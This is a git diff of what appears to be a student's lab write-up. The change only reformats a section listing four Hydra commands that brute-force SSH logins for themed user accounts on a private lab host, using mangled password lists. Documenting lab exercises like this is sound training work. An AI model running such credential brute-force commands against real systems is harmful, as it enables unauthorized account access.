@@ -39,10 +39,14 @@ Deliverable 5.  For at least 3 shire staff, bypass authentication on the protect
 ![image](https://user-images.githubusercontent.com/71150667/226807600-75fd629b-3d94-419a-95f5-a634116016a5.png)
 
 ## SSH HYDRA
-`hydra -l bilbo.baggins -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh`
-`hydra -l frodo.baggins -P frodo.mangled.txt 10.0.5.21 -t 4 ssh`
-`hydra -l peregrin.took -P pippin.mangled.txt 10.0.5.21 -t 4 ssh `
-`hydra -l samwise.gamgee -P samwise.mangled.txt 10.0.5.21 -t 4 ssh`
+`hydra -l bilbo.baggins -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh` <br>
+
+`hydra -l frodo.baggins -P frodo.mangled.txt 10.0.5.21 -t 4 ssh` <br>
+
+`hydra -l peregrin.took -P pippin.mangled.txt 10.0.5.21 -t 4 ssh ` <br>
+
+`hydra -l samwise.gamgee -P samwise.mangled.txt 10.0.5.21 -t 4 ssh` <br>
+
 
 
 
